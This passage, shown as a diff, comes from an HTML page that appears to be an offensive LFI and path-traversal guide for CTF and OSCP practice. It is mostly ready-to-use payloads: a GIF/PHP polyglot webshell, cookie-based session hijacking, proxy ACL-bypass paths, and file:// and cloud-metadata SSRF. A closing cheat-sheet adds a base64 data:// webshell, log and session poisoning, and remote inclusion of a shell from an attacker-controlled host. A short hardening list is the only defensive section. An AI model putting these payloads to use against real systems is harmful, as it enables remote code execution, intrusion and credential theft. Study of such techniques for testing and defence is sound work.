+<pre><code><span class="ln"><span class="c-cmt"># Polyglot: a valid GIF that is also PHP</span></span><span class="ln">GIF89a;</span><span class="ln">&lt;?php system($_GET['c']); ?&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Upload it, find where it lands, include it:</span></span><span class="ln">?page=../../../var/www/html/uploads/avatar.gif&amp;c=id</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Race condition: PHP writes multipart uploads to /tmp/php* briefly.</span></span><span class="ln"><span class="c-cmt"># Spray requests including /tmp/phpXXXXXX while uploading -&gt; win the race.</span></span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="lfi-to-logs-session-theft">LFI to logs = session theft</h2>
+<p>Even without RCE, the <code>access.log</code> leaks valuable stuff. Look for tokens and creds that travelled in the URL or headers:</p>
+<pre><code><span class="ln"><span class="c-cmt"># In the log you see something like:</span></span><span class="ln"><span class="c-cmt"># &quot;GET /panel HTTP/1.1&quot; ... Cookie: PHPSESSID=9f3c...e1</span></span><span class="ln"><span class="c-cmt"># -&gt; session hijacking without a password:</span></span><span class="ln">curl -s https://target/panel -H 'Cookie: PHPSESSID=9f3c...e1'</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Creds via GET:  /login?user=admin&amp;pass=...</span></span><span class="ln"><span class="c-cmt"># Tokens:  ?PHPSESSID=... ?sid=... ?token=... ?api_key=...</span></span><span class="ln blank">&nbsp;</span></code></pre>
+<h1 data-cat="traversal" id="proxy">Reverse proxy &amp; normalization</h1>
+<p>A reverse proxy (nginx) normalizes the URL, and the backend normalizes again. If they <strong>normalize differently</strong>, the process is vulnerable: the proxy sees a "safe" path and the backend rebuilds another. Before matching <code>location</code>, nginx decodes <code>%XX</code>, resolves <code>.</code>/<code>..</code> and collapses <code>//</code>.</p>
+<p><strong>Misconfigured nginx alias</strong> (missing trailing slash):</p>
+<pre><code><span class="ln">location /images { alias /data/w3/images/; }     # VULNERABLE (no trailing /)</span><span class="ln"><span class="c-cmt"># /images../app/config.env  -&gt;  /data/w3/images../app/config.env  -&gt;  /data/w3/app/config.env</span></span><span class="ln blank">&nbsp;</span></code></pre>
+<p><strong>Tomcat behind a proxy</strong> — the proxy denies <code>/manager</code> (403), but Tomcat reads <code>/..;/</code> as <code>/../</code>:</p>
+<pre><code><span class="ln">/index.jsf            -&gt; 200 OK</span><span class="ln">/manager              -&gt; 403 (blocked by the proxy)</span><span class="ln">/whatever/..;/manager -&gt; 200 (bypasses the proxy ACL)</span><span class="ln blank">&nbsp;</span></code></pre>
+<p><strong>Normalization payloads</strong> (to bypass ACLs on <code>/admin</code>, <code>/api/private</code>, <code>/debug</code>):</p>
+<table>
+<thead>
+<tr>
+<th>Payload</th>
+<th>Effect</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>//admin</code></td>
+<td>Evade matching via duplicate slashes</td>
+</tr>
+<tr>
+<td><code>/%2fadmin</code></td>
+<td>Encoded slash; backend decodes it differently</td>
+</tr>
+<tr>
+<td><code>/public/../admin</code></td>
+<td>Traversal into a protected route</td>
+</tr>
+<tr>
+<td><code>/admin/./</code> · <code>/admin/</code></td>
+<td>Trailing-slash differences</td>
+</tr>
+<tr>
+<td><code>/ADMIN</code></td>
+<td>Case-sensitivity mismatch proxy vs backend</td>
+</tr>
+<tr>
+<td><code>/api%2f..%2fadmin</code></td>
+<td>Encoding + path confusion</td>
+</tr>
+<tr>
+<td><code>/admin%00.jpg</code></td>
+<td>Null byte: proxy sees a static <code>.jpg</code>, backend truncates at <code>%00</code></td>
+</tr>
+</tbody>
+</table>
+<h1 data-cat="lfi" id="html2pdf">HTML-to-PDF / SSRF</h1>
+<p>When the app turns <strong>HTML you control</strong> into a PDF server-side, the render engine can load <code>&lt;img&gt;</code>, <code>&lt;iframe&gt;</code>, <code>&lt;link&gt;</code>. If it accepts the <code>file://</code> scheme, you read local files inside the generated PDF.</p>
+<pre><code><span class="ln">&lt;iframe src=&quot;file:///etc/passwd&quot; width=&quot;800&quot; height=&quot;500&quot;&gt;&lt;/iframe&gt;</span><span class="ln">&lt;img src=&quot;file:///var/www/html/config.php&quot;&gt;</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>Also a classic SSRF vector: try <code>http://169.254.169.254/</code> (cloud metadata) in the same input.</p>
+<h1 id="tooling">Tooling</h1>
+<p>Each tool here is for <strong>recon speed or for automating a known chain</strong> — none of them find the bug for you.</p>
+<p><strong>ffuf</strong> — throw many paths/parameters at the endpoint and see which ones return something different. Two jobs:</p>
+<pre><code><span class="ln"><span class="c-cmt"># Find readable files — fuzz the VALUE with a path wordlist</span></span><span class="ln">ffuf -u 'http://target/index.php?page=FUZZ' \</span><span class="ln">     -w /usr/share/seclists/Fuzzing/LFI/LFI-Jhaddix.txt -fc 404</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Discover the vulnerable PARAMETER — fuzz the name with a fixed traversal payload</span></span><span class="ln">ffuf -u 'http://target/index.php?FUZZ=../../../../etc/passwd' \</span><span class="ln">     -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -fc 404</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>Add <code>-fs &lt;size&gt;</code> to hide the common "not found" response size, or <code>-fc 404</code> to drop 404s — otherwise every request looks like a hit.</p>
+<p><strong>SecLists</strong> — the wordlists ffuf feeds on. File lists in <code>Fuzzing/LFI/</code> (<code>LFI-Jhaddix.txt</code>, <code>LFI-gracefulsecurity-linux.txt</code>, <code>...-windows.txt</code>); parameter names in <code>Discovery/Web-Content/burp-parameter-names.txt</code>.</p>
+<p><strong>php_filter_chain_generator</strong> (synacktiv) — turns an LFI with <strong>no writable file</strong> into RCE by building the payload through a <code>php://filter</code> chain. Use it when there's no log, upload or session to poison.</p>
+<pre><code><span class="ln">python3 php_filter_chain_generator.py --chain '&lt;?php system($_GET[&quot;cmd&quot;]); ?&gt;'</span><span class="ln blank">&nbsp;</span></code></pre>
+<p><strong>Burp Intruder</strong> — manual fuzzing with the built-in "Fuzzing - path traversal" payload set. Good for tuning encodings byte by byte to see what the WAF lets through.</p>
+<p><strong>Automated LFI exploiters</strong> (LFISuite, liffy, Kadimus) — automate log / <code>/proc</code> / <code>data://</code> poisoning straight to a shell. Useful to <em>learn</em> the chains in CTFs and labs, but they're automatic exploitation tools: treat them like sqlmap and keep them out of the OSCP exam. Do the chain by hand there.</p>
+<h1 id="hardening">Hardening</h1>
+<ul>
+<li><strong>Allowlist</strong> of permitted files (a <code>switch</code>/map <code>home =&gt; home.php</code>); never pass input straight to <code>include</code>/<code>require</code>.</li>
+<li>If you need part of the name: <code>basename()</code> + <code>realpath()</code> and check the result <strong>starts</strong> with the allowed directory.</li>
+<li>Disable <code>allow_url_include</code> and <code>allow_url_fopen</code>.</li>
+<li><code>open_basedir</code> to jail PHP; <code>disable_functions</code> for <code>system</code>, <code>exec</code>, etc.</li>
+<li>Logs and sessions with least privilege (so <code>www-data</code> can't include/read what it shouldn't).</li>
+<li>WAF only as defense in depth, not the primary control (encoding bypasses it).</li>
+</ul>
+<h1 id="cheatsheet">Cheat-sheet</h1>
+<pre><code><span class="ln"><span class="c-cmt"># --- CONFIRM ---</span></span><span class="ln">../../../../etc/passwd                       # arbitrary read (world-readable)</span><span class="ln">../js/login.js                               # path control with a known file</span><span class="ln">?page=&amp;page=home                             # duplicate param -&gt; leak abs path</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># --- TRAVERSAL / BYPASS ---</span></span><span class="ln">/etc/passwd                                  # absolute (filter only blocks ../)</span><span class="ln">/var/www/images/../../../etc/passwd          # base folder required</span><span class="ln">....//....//etc/passwd                       # non-recursive strip</span><span class="ln">%252e%252e%252fetc%252fpasswd                # double encoding</span><span class="ln">%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd         # UTF-8 overlong</span><span class="ln">../../../etc/passwd%00.png                   # fixed suffix (legacy)</span><span class="ln">/whatever/..;/..;/etc/passwd                 # Tomcat ..;/</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># --- SOURCE DISCLOSURE ---</span></span><span class="ln">php://filter/convert.base64-encode/resource=config.php</span><span class="ln">php://filter/read=string.rot13/resource=index.php</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># --- RCE: WRAPPERS ---</span></span><span class="ln">data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+&amp;cmd=id</span><span class="ln">?page=php://input&amp;cmd=id                      # body: &lt;?php system($_GET['cmd']);?&gt;</span><span class="ln">expect://id</span><span class="ln">python3 php_filter_chain_generator.py --chain '&lt;?php system($_GET[&quot;cmd&quot;]);?&gt;'</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># --- RCE: LOG POISONING ---</span></span><span class="ln">curl http://t/ -H 'User-Agent: &lt;?php system($_GET[&quot;c&quot;]);?&gt;'</span><span class="ln">?page=/var/log/apache2/access.log&amp;c=id</span><span class="ln">ssh '&lt;?php system($_GET[&quot;c&quot;]);?&gt;'@t ; ?page=/var/log/auth.log&amp;c=id</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># --- RCE: SESSION / UPLOAD / PROC ---</span></span><span class="ln">?page=/var/lib/php/sessions/sess_&lt;PHPSESSID&gt;&amp;c=id</span><span class="ln">?page=../../../var/www/html/uploads/shell.gif&amp;c=id   # GIF89a; &lt;?php ... ?&gt;</span><span class="ln">?page=/proc/self/environ&amp;c=id                 # poison via User-Agent</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># --- RFI ---</span></span><span class="ln">?page=http://&lt;YOUR_IP&gt;:8000/shell.txt&amp;c=id    # allow_url_include=On</span><span class="ln">?page=\\10.0.0.1\share\shell.php              # Windows SMB</span><span class="ln blank">&nbsp;</span></code></pre>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+let curCat='';
+heads.forEach(h=>{
+  if(h.tagName==='H1') curCat = h.dataset.cat || '';
+  const a=document.createElement('a');
+  a.href='#'+h.id; a.textContent=h.textContent;
+  if(h.tagName==='H2') a.className='sub';
+  a.dataset.id=h.id;
+  a.dataset.cat = h.dataset.cat || curCat;
+  nav.appendChild(a);
+});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+let activeCat='';
+function applyFilters(){
+  const q=f.value.trim().toLowerCase();
+  links.forEach(l=>{
+    const okCat=(activeCat==='' || l.dataset.cat==='' || l.dataset.cat===activeCat);
+    const okTxt=(!q || l.textContent.toLowerCase().includes(q));
+    l.classList.toggle('hidden', !(okCat && okTxt));
+  });
+}
+f.addEventListener('input', applyFilters);
+document.querySelectorAll('.chip').forEach(c=>c.onclick=()=>{
+  activeCat=c.dataset.cat;
+  document.querySelectorAll('.chip').forEach(x=>x.classList.remove('on'));
+  c.classList.add('on');
+  applyFilters();
+});
+
+const KEY='lfi-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
